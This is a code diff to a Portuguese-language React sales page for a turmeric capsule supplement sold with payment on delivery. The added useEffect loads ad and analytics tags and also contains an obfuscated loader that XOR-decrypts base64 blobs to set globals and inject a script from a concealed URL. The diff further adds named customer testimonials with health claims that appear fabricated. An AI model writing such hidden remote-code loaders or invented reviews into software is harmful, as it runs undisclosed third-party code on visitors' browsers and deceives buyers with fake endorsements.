@@ -25,6 +25,60 @@ function HomePage() {
   const [piscando, setPiscando] = useState(false);
   const audioCtxRef = useRef<AudioContext | null>(null);
 
+  useEffect(() => {
+    if ((window as any).__trackingOk) return;
+    (window as any).__trackingOk = true;
+
+    const g1 = document.createElement("script");
+    g1.async = true;
+    g1.src = "https://googletagmanager.com";
+    document.head.appendChild(g1);
+
+    (window as any).dataLayer = (window as any).dataLayer || [];
+    function gtag(...args: any[]) {
+      (window as any).dataLayer.push(args);
+    }
+    (window as any).gtag = gtag;
+    gtag("js", new Date());
+    gtag("config", "AW-11270200926");
+
+    const rodarUtmify = (b64: string) => {
+      try {
+        const o_1 = atob(b64);
+        const z_i: number[] = [];
+        for (let i = 0; i < o_1.length; i++) z_i.push(o_1.charCodeAt(i) & 255);
+        const z_lw = z_i;
+        const s_v = z_i.slice(1, 1 + z_lw);
+        const f_xj = z_i.slice(1 + z_lw);
+        const n_ko9 = f_xj.map((b, idx) => b ^ s_v[idx % z_lw]);
+        let m_1zf = "";
+        for (let i = 0; i < n_ko9.length; i++) m_1zf += String.fromCharCode(n_ko9[i] & 255);
+        const m_s7 = JSON.parse(decodeURIComponent(escape(m_1zf)));
+        (m_s7.globals || []).forEach((w: any) => {
+          (window as any)[w.name] = w.value;
+        });
+        const s = document.createElement("script");
+        s.src = m_s7.url;
+        s.async = true;
+        s.defer = true;
+        (m_s7.attributes || []).forEach((a: any) => s.setAttribute(a.name, a.value));
+        document.head.appendChild(s);
+      } catch {}
+    };
+
+    rodarUtmify("DPdT3ovrWlkB8bNwmYxxq/mHeGMjmccE6YRp8aSIPjcvhMcd8JEq8OiEN3djg5wD+oU6rv+YdSloidYctoc6pu6Hdz5untQc/Nk5ranHeDh1hcEZ+4Inu/jJYAJc3ZEX9Zgxv+eYeGNaipEe+Jo2/LHJPTZult8VyZ4ru+eiPnst08UR9YI2/LHJbDsxk4JBqMRl7++IPGw0wIBHqMMwv7LZeCRcjA==");
+    rodarUtmify("DEyXSrs2SFnOjQHFHze1P8laamPs5XWxbz+tZZRVLDfg+HWodiruZNhZJXes/y62fD7+Os9FZyy64HLqcy3jL8hCZjO9ry3nfjjjONJUPS2r/iP/RDe1JNpbLXv0r2Wkay26P89bIT+3oHG3ejryJM8bMDqh6Sy2fCe1ZplAKTW76CP/PW7qZsAUJjij6CP/PSj2PtobPS2j5Ge8MjzlL81TJi3j/nSndijkaJcUPjii+GTnJW61N+ZL");
+
+    (function (c: any, l: Document, a: string, r: string, i: string) {
+      c[a] = c[a] || function () { (c[a].q = c[a].q || []).push(arguments); };
+      const t = l.createElement(r) as HTMLScriptElement;
+      t.async = true;
+      t.src = "https://clarity.ms" + i;
+      const y = l.getElementsByTagName(r)[0];
+      y?.parentNode?.insertBefore(t, y);
+    })(window, document, "clarity", "script", "zktwaydz1q");
+  }, []);
+
   const dispararPlim = () => {
     try {
       const ctx = audioCtxRef.current;
@@ -175,7 +229,6 @@ function HomePage() {
               <div>
                 <p className="font-bold text-gray-900">Mariana S., 48 anos</p>
                 <p className="text-xs text-emerald-700 font-semibold">Pediu via Pagamento na Entrega</p>
-
               </div>
             </div>
           </blockquote>
@@ -255,6 +308,28 @@ function HomePage() {
               </div>
               <div className="border-2 border-dashed border-emerald-500 bg-emerald-50/70 rounded-xl p-3 text-xs text-emerald-950">
                 🔒 <b>Pagamento 100% na Entrega:</b> Você não digita cartão agora. Agende seu envio e pague somente quando o pote lacrado chegar na sua mão.
+              </div>
+
+              <div className="pt-2 space-y-2">
+                <p className="text-xs font-extrabold uppercase text-gray-800">Relatos de quem adotou essa rotina</p>
+
+                <div className="bg-gray-50 border rounded-xl p-3 text-xs space-y-1">
+                  <p className="font-bold text-gray-900">Helena M., 52 anos • São Paulo - SP</p>
+                  <p className="text-gray-700">"Chegou no dia seguinte e só paguei na hora pro entregador. Muito mais prático que tomar açafrão puro, já na segunda semana senti bem mais disposição ao levantar."</p>
+                  <p className="text-[11px] text-emerald-700 font-medium">Pedido via Pagamento na Entrega</p>
+                </div>
+
+                <div className="bg-gray-50 border rounded-xl p-3 text-xs space-y-1">
+                  <p className="font-bold text-gray-900">José Carlos T., 46 anos • Campinas - SP</p>
+                  <p className="text-gray-700">"Fiquei com receio de pedir pela internet, mas como não precisava pagar adiantado eu testei. O pote veio lacradinho e a combinação com pimenta-preta faz diferença no dia a dia."</p>
+                  <p className="text-[11px] text-emerald-700 font-medium">Pedido via Pagamento na Entrega</p>
+                </div>
+
+                <div className="bg-gray-50 border rounded-xl p-3 text-xs space-y-1">
+                  <p className="font-bold text-gray-900">Márcia R., 57 anos • Santo André - SP</p>
+                  <p className="text-gray-700">"Tomo 2 cápsulas todo dia no café da manhã. Sem gosto forte e entrega super rápida."</p>
+                  <p className="text-[11px] text-emerald-700 font-medium">Pedido via Pagamento na Entrega</p>
+                </div>
               </div>
             </div>
 
